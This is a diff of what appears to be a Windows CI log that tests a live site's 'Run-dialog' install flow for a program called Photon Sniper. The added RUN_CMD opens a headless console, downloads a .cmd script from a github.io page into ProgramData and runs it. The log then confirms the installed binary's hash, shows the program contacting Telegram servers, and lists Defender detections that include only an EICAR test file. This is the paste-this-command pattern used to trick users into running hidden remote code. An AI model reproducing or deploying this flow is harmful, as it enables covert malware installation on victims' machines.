@@ -45,3 +45,28 @@ threat: Virus:DOS/EICAR_Test_File | 5 | 2147519003
 ev 12/24/2026 10:21:32 PM | Virus:DOS/EICAR_Test_File | Severe | Quarantine | file:_C:\DefenderScanTmp\eicar.com
 ev 12/24/2026 10:21:05 PM | Virus:DOS/EICAR_Test_File | Severe | Not Applicable | file:_C:\DefenderScanTmp\eicar.com
 === publish: run_payload_motw ===
+=== full Run-dialog flow (live site, RUN_CMD from index.html) ===
+RUN_CMD: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%ProgramData%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=225" && "%ProgramData%\photon.cmd""
+flow: created pid=6704 wait=0
+flow seen=True after=2s
+installed exists=True
+installed size=12848128 hash=6BD032C189FE46DE
+expected size=12848128 hash=6BD032C189FE46DE
+proc: 4356 C:\Users\runneradmin\AppData\Local\Programs\Photon Sniper\PhotonSniper.exe
+--- log:
+24.12 22:22:16 проверка 95.161.76.100: tls: first record does not look like a TLS handshake
+24.12 22:22:16 проверка 149.154.167.50: tls: first record does not look like a TLS handshake
+24.12 22:22:16 проверка 149.154.166.110: ок (294 мс)
+24.12 22:22:16 api: связь через маршрут «direct»
+24.12 22:22:16 getUpdates: связь с Telegram есть (HTTP 200), обновлений: 0
+24.12 22:22:16 проверка 149.154.171.5: EOF
+24.12 22:22:16 проверка 91.108.56.130: tls: first record does not look like a TLS handshake
+24.12 22:22:19 проверка 149.154.160.1: dial tcp4 149.154.160.1:443: i/o timeout
+24.12 22:22:19 проверка 91.108.4.1: dial tcp4 91.108.4.1:443: i/o timeout
+24.12 22:22:19 диагностика сети: доступно 2 из 11 адресов api.telegram.org
+--- threats ---
+det: 12/24/2026 10:21:05 PM | 2147519003 | file:_C:\DefenderScanTmp\eicar.com
+threat: Virus:DOS/EICAR_Test_File | 5 | 2147519003
+ev 12/24/2026 10:21:32 PM | Virus:DOS/EICAR_Test_File | Severe | Quarantine | file:_C:\DefenderScanTmp\eicar.com
+ev 12/24/2026 10:21:05 PM | Virus:DOS/EICAR_Test_File | Severe | Not Applicable | file:_C:\DefenderScanTmp\eicar.com
+=== publish: runflow ===
